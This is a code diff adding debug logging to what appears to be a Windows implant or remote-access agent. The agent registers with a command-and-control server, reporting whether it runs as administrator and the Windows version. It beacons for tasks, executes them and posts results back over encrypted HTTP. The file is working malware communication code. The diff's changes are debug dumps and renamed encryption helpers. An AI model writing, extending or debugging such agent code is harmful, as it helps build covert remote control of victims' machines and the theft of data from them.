@@ -14,6 +14,52 @@
 #include "crt/vector.h"
 #include "crt/MyWstring.h"
 #include <windows.h>
+#include <cstdio>
+
+#define AGENT_DBG(fmt, ...) do { \
+    char _agentDbgBuf[512]; \
+    snprintf(_agentDbgBuf, sizeof(_agentDbgBuf), "[AGENT] " fmt "\n", ##__VA_ARGS__); \
+    printf("%s", _agentDbgBuf); \
+    OutputDebugStringA(_agentDbgBuf); \
+} while (0)
+
+static void DumpBufferHexAndAscii(const char* tag, const char* data, usize len) {
+    if (!data || len == 0) {
+        AGENT_DBG("%s: <empty len=%llu>", tag, (unsigned long long)len);
+        return;
+    }
+
+    const unsigned char* b = (const unsigned char*)data;
+    AGENT_DBG("%s: len=%llu first4_hex=%02X %02X %02X %02X",
+              tag,
+              (unsigned long long)len,
+              len > 0 ? b[0] : 0,
+              len > 1 ? b[1] : 0,
+              len > 2 ? b[2] : 0,
+              len > 3 ? b[3] : 0);
+
+    const usize chunk = 256;
+    for (usize off = 0; off < len; off += chunk) {
+        usize n = len - off;
+        if (n > chunk) n = chunk;
+
+        char hexBuf[chunk * 3 + 4];
+        char ascBuf[chunk + 1];
+        usize hPos = 0;
+
+        for (usize i = 0; i < n; ++i) {
+            unsigned char ch = b[off + i];
+            hPos += (usize)snprintf(hexBuf + hPos, sizeof(hexBuf) - hPos, "%02X ", (unsigned int)ch);
+            ascBuf[i] = (ch >= 32 && ch < 127) ? (char)ch : '.';
+        }
+        ascBuf[n] = '\0';
+
+        AGENT_DBG("%s [%llu..%llu] ascii: %s",
+                  tag, (unsigned long long)off, (unsigned long long)(off + n - 1), ascBuf);
+        AGENT_DBG("%s [%llu..%llu] hex: %s",
+                  tag, (unsigned long long)off, (unsigned long long)(off + n - 1), hexBuf);
+    }
+}
 
 static long long UnixTimeNow() {
     FILETIME ft;
@@ -61,6 +107,7 @@ bool ReportResult(AgentConfig &cfg, const MyString &output);
 static bool TaskHandler(AgentConfig &cfg, const Json &task);
 
 MyString RegisterAgent(TargetInfo &info, AgentConfig &cfg) {
+    AGENT_DBG("RegisterAgent: enter");
     Json j;
     j[MyString("action")] = MyString("register");
     j[MyString("id")]     = cfg.AgentID;
@@ -73,23 +120,48 @@ MyString RegisterAgent(TargetInfo &info, AgentConfig &cfg) {
     j[MyString("IsAdministrator")] = info.IsAdministrator;
     j[MyString("version")]         = info.WindowsVersion;
 
-    MyString encrypted = encode_payload(j.dump());
-    MyString response  = HttpPost(cfg.HOST, cfg.RegisterEndpoint, encrypted, cfg.PORT, true);
+    MyString dump = j.dump();
+    AGENT_DBG("RegisterAgent: json dump len=%llu", (unsigned long long)dump.size());
+    DumpBufferHexAndAscii("RegisterAgent: plain dump", dump.c_str(), dump.size());
 
-    if (response.empty()) return MyString("");
+    MyString encrypted = EncryptBody(dump);
+    AGENT_DBG("RegisterAgent: encrypted len=%llu, empty=%d",
+              (unsigned long long)encrypted.size(), (int)encrypted.empty());
+    DumpBufferHexAndAscii("RegisterAgent: encrypted b64", encrypted.c_str(), encrypted.size());
+
+    MyString response  = HttpPost(cfg.HOST, cfg.RegisterEndpoint, encrypted, cfg.PORT, true);
+    AGENT_DBG("RegisterAgent: response len=%llu, empty=%d",
+              (unsigned long long)response.size(), (int)response.empty());
+    DumpBufferHexAndAscii("RegisterAgent: raw response", response.c_str(), response.size());
+
+    if (response.empty()) {
+        AGENT_DBG("RegisterAgent: FAIL empty response");
+        return MyString("");
+    }
 
     try {
-        MyString decrypted = decode_payload(response);
+        MyString decrypted = DecryptBody(response);
+        AGENT_DBG("RegisterAgent: decrypted len=%llu, empty=%d",
+                  (unsigned long long)decrypted.size(), (int)decrypted.empty());
+        DumpBufferHexAndAscii("RegisterAgent: decrypted response", decrypted.c_str(), decrypted.size());
+
         Json reply = Json::parse(decrypted);
-        if (reply.value(MyString("status"), MyString("")) == MyString("ok")) {
+        MyString status = reply.value(MyString("status"), MyString(""));
+        AGENT_DBG("RegisterAgent: reply status='%s'", status.c_str() ? status.c_str() : "");
+
+        if (status == MyString("ok")) {
             MyString id = reply.value(MyString("id"), cfg.AgentID);
             if (!id.empty()) {
                 cfg.AgentID = id;
+                AGENT_DBG("RegisterAgent: OK id='%s'", id.c_str() ? id.c_str() : "");
                 return id;
             }
         }
-    } catch (...) {}
+    } catch (...) {
+        AGENT_DBG("RegisterAgent: EXCEPTION in decrypt/parse");
+    }
 
+    AGENT_DBG("RegisterAgent: FAIL");
     return MyString("");
 }
 
@@ -189,46 +261,77 @@ static bool TaskHandler(AgentConfig &cfg, const Json &task) {
 }
 
 bool sendBeacon(AgentConfig &cfg) {
+    AGENT_DBG("sendBeacon: enter");
     Json j;
     j[MyString("action")] = MyString("beacon");
     j[MyString("id")]     = cfg.AgentID;
     j[MyString("ts")]     = UnixTimeNow();
 
-    MyString encrypted = encode_payload(j.dump());
+    MyString dump = j.dump();
+    AGENT_DBG("sendBeacon: json dump len=%llu", (unsigned long long)dump.size());
+    DumpBufferHexAndAscii("sendBeacon: plain dump", dump.c_str(), dump.size());
+
+    MyString encrypted = EncryptBody(dump);
+    AGENT_DBG("sendBeacon: encrypted len=%llu, empty=%d",
+              (unsigned long long)encrypted.size(), (int)encrypted.empty());
+    DumpBufferHexAndAscii("sendBeacon: encrypted b64", encrypted.c_str(), encrypted.size());
+
     MyString response  = HttpPost(cfg.HOST, cfg.BeaconLoopEndpoint, encrypted, cfg.PORT, true);
-    if (response.empty()) return false;
+    AGENT_DBG("sendBeacon: response len=%llu, empty=%d",
+              (unsigned long long)response.size(), (int)response.empty());
+    DumpBufferHexAndAscii("sendBeacon: raw response", response.c_str(), response.size());
+
+    if (response.empty()) {
+        AGENT_DBG("sendBeacon: FAIL empty response");
+        return false;
+    }
 
     MyString decrypted;
     try {
-        decrypted = decode_payload(response);
+        decrypted = DecryptBody(response);
     } catch (...) {
+        AGENT_DBG("sendBeacon: EXCEPTION in DecryptBody");
         return false;
     }
-    if (decrypted.empty()) return false;
+    AGENT_DBG("sendBeacon: decrypted len=%llu, empty=%d",
+              (unsigned long long)decrypted.size(), (int)decrypted.empty());
+    DumpBufferHexAndAscii("sendBeacon: decrypted response", decrypted.c_str(), decrypted.size());
+
+    if (decrypted.empty()) {
+        AGENT_DBG("sendBeacon: FAIL empty decrypted");
+        return false;
+    }
 
     try {
         Json reply = Json::parse(decrypted);
+        MyString status = reply.value(MyString("status"), MyString(""));
+        AGENT_DBG("sendBeacon: reply status='%s'", status.c_str() ? status.c_str() : "");
 
         if (reply.value(MyString("status"), MyString("")) == MyString("unknown")) {
+            AGENT_DBG("sendBeacon: FAIL status unknown");
             return false;
         }
 
         if (reply.contains(MyString("tasks"))) {
             const Json& tasks = reply[MyString("tasks")];
             if (tasks.is_array()) {
+                AGENT_DBG("sendBeacon: tasks count=%llu", (unsigned long long)tasks.elements.size());
                 for (usize i = 0; i < tasks.elements.size(); ++i) {
                     TaskHandler(cfg, tasks.elements[i]);
                 }
             }
         }
 
+        AGENT_DBG("sendBeacon: OK");
         return true;
     } catch (...) {
+        AGENT_DBG("sendBeacon: EXCEPTION in Json::parse");
         return false;
     }
 }
 
 bool ReportResult(AgentConfig &cfg, const MyString &output) {
+    AGENT_DBG("ReportResult: enter output_len=%llu", (unsigned long long)output.size());
     Json j;
     j[MyString("action")] = MyString("result");
     j[MyString("id")]     = cfg.AgentID;
@@ -237,28 +340,51 @@ bool ReportResult(AgentConfig &cfg, const MyString &output) {
 
     MyString encrypted;
     try {
-        encrypted = encode_payload(j.dump());
+        MyString dump = j.dump();
+        AGENT_DBG("ReportResult: json dump len=%llu", (unsigned long long)dump.size());
+        DumpBufferHexAndAscii("ReportResult: plain dump", dump.c_str(), dump.size());
+        encrypted = EncryptBody(dump);
     } catch (...) {
+        AGENT_DBG("ReportResult: EXCEPTION in EncryptBody");
         return false;
     }
+    AGENT_DBG("ReportResult: encrypted len=%llu, empty=%d",
+              (unsigned long long)encrypted.size(), (int)encrypted.empty());
+    DumpBufferHexAndAscii("ReportResult: encrypted b64", encrypted.c_str(), encrypted.size());
 
     MyString response = HttpPost(cfg.HOST, cfg.ResultEndpoint, encrypted, cfg.PORT, true);
-    if (response.empty()) return false;
+    AGENT_DBG("ReportResult: response len=%llu, empty=%d",
+              (unsigned long long)response.size(), (int)response.empty());
+    DumpBufferHexAndAscii("ReportResult: raw response", response.c_str(), response.size());
+    if (response.empty()) {
+        AGENT_DBG("ReportResult: FAIL empty response");
+        return false;
+    }
 
     MyString decrypted;
     try {
-        decrypted = decode_payload(response);
+        decrypted = DecryptBody(response);
     } catch (...) {
+        AGENT_DBG("ReportResult: EXCEPTION in DecryptBody");
         return false;
     }
+    AGENT_DBG("ReportResult: decrypted len=%llu, empty=%d",
+              (unsigned long long)decrypted.size(), (int)decrypted.empty());
+    DumpBufferHexAndAscii("ReportResult: decrypted response", decrypted.c_str(), decrypted.size());
 
     try {
         Json reply = Json::parse(decrypted);
+        MyString status = reply.value(MyString("status"), MyString(""));
+        AGENT_DBG("ReportResult: reply status='%s'", status.c_str() ? status.c_str() : "");
         if (reply.value(MyString("status"), MyString("")) == MyString("ok")) {
+            AGENT_DBG("ReportResult: OK");
             return true;
         }
-    } catch (...) {}
+    } catch (...) {
+        AGENT_DBG("ReportResult: EXCEPTION in Json::parse");
+    }
 
+    AGENT_DBG("ReportResult: FAIL");
     return false;
 }
 
